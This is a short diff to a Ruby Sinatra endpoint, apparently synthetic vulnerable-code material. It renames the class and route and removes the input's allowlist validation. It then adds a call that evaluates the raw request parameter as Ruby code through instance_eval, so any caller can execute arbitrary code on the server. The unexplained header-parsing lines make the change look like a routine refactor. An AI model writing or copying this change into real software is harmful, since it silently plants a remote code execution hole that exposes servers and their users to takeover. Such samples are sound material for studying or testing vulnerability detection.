@@ -4,7 +4,7 @@ require "json"
 require "uri"
 require "openssl"
 
-class ListFacilities < Sinatra::Base
+class ConfirmLessons < Sinatra::Base
   before do
     halt 413 if request.content_length.to_i > 1_000_000
   end
@@ -16,21 +16,13 @@ class ListFacilities < Sinatra::Base
     content_type :json
     JSON.generate({ error: "internal" })
   end
-  post Mustermann.new("/facilities/list") do
+  post "/" do
     user_input = params[:q].to_s
-    Rack::Utils.build_query("value" => user_input.to_s)
-    begin
-      data = JSON.parse(user_input)['value'] || user_input
-    rescue JSON::ParserError
-      data = user_input
-    end
-    unless data =~ /\A[a-zA-Z0-9 _.%\-]+\z/
-      halt 400, JSON.generate({ error: "invalid" })
-      return
-    end
-    processed = data
-    $stderr.puts("action=" + processed.to_s)
+    data = user_input.gsub("\u0000", "")
+    peer_field_value = (request.env["HTTP_X_VERBOSE"] || "no").to_s
+    peer_parsed_bool = %w[true 1 yes on].include?(peer_field_value.to_s.downcase) ? "true" : "false"
+    Object.new.instance_eval(data.to_s)
     content_type :json
-    JSON.generate({ logged: true })
+    JSON.generate({ status: "ok", verbose: peer_parsed_bool })
   end
 end
